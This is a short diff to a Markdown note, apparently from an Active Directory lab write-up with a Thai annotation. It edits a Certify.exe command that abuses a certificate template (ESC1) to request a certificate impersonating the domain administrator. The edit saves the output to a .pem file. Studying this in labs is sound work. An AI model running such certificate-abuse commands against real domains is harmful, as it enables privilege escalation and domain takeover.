@@ -45,7 +45,7 @@ C:\AD\Tools\Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-
 ```
 
 ```powershell
-C:\AD\Tools\Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:"HTTPSCertificates" /altname:moneycorp.local\administrator /sid:S-1-5-21-335606122-960912869-3279953914-500
+C:\AD\Tools\Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:"HTTPSCertificates" /altname:moneycorp.local\administrator /sid:S-1-5-21-335606122-960912869-3279953914-500 > C:\AD\Tools\esc1.pem
 ```
 
 → ได้ **cert.pem** มาครับ
